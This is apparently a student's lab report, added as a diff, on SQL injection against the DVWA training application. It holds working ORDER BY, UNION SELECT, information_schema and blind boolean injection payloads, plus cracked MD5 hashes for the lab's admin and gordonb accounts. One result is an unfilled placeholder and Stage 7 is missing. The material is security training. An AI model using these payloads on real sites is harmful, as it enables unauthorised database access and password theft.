@@ -1,0 +1,85 @@
+STAGE 3 - DETERMINE COLUMN COUNT
+
+Query 1:
+1' ORDER BY 1 -- 
+Result: Success. Admin record displayed.
+Explanation: Column 1 exists.
+
+Query 2:
+1' ORDER BY 2 -- 
+Result: Success. Admin record displayed.
+Explanation: Column 2 exists.
+
+Query 3:
+1' ORDER BY 3 -- 
+Result: Failed. Unknown column '3' in 'ORDER BY'.
+Explanation: Column 3 does not exist.
+
+Final Finding: The query returns exactly 2 columns.
+
+STAGE 4 - DATABASE IDENTIFICATION
+
+Query:
+0' UNION SELECT VERSION(), DATABASE() -- 
+
+ID: 0' UNION SELECT VERSION(), DATABASE() -- 
+First name: 10.11.20-MariaDB-ubu2204
+Surname: dvwa
+
+Explanation:
+VERSION() returns the database server version.
+DATABASE() returns the current database name.
+
+STAGE 5 - DATABASE SCHEMA ENUMERATION
+
+Query 1:
+0' UNION SELECT table_name, table_schema FROM information_schema.tables WHERE table_schema = DATABASE() -- 
+
+Result:
+[Write the actual table names displayed]
+
+Explanation:
+information_schema.tables stores metadata
+about the tables in the database.
+
+The query lists tables belonging to
+the currently selected database (dvwa).
+
+STAGE 6 - BLIND BOOLEAN SQL INJECTION
+
+1. 1' AND LENGTH((SELECT password FROM users WHERE user='admin' LIMIT 1)) > 16 #
+Result: TRUE - Admin displayed.
+
+2. 1' AND LENGTH((SELECT password FROM users WHERE user='admin' LIMIT 1)) > 24 #
+Result: TRUE - Admin displayed.
+
+3. 1' AND LENGTH((SELECT password FROM users WHERE user='admin' LIMIT 1)) > 28 #
+Result: TRUE - Admin displayed.
+
+4. 1' AND LENGTH((SELECT password FROM users WHERE user='admin' LIMIT 1)) > 30 #
+Result: TRUE - Admin displayed.
+
+5. 1' AND LENGTH((SELECT password FROM users WHERE user='admin' LIMIT 1)) > 31 #
+Result: TRUE - Admin displayed.
+
+6. 1' AND LENGTH((SELECT password FROM users WHERE user='admin' LIMIT 1)) > 32 #
+Result: FALSE - No matching user displayed.
+
+Conclusion: Admin password hash length = 32 characters.
+
+STAGE 8 - PASSWORD HASH TESTING
+
+Tool: CrackStation.net
+Hash Type: MD5
+
+Account 1: admin
+Hash: 5f4dcc3b5aa765d61d8327deb882cf99
+Plaintext: password
+Result: Exact match - cracked
+
+Account 2: gordonb
+Hash: e99a18c428cb38d5f260853678922e03
+Plaintext: abc123
+Result: Exact match - cracked
+
+Conclusion: Both DVWA lab password hashes were successfully identified using an online hash lookup service.
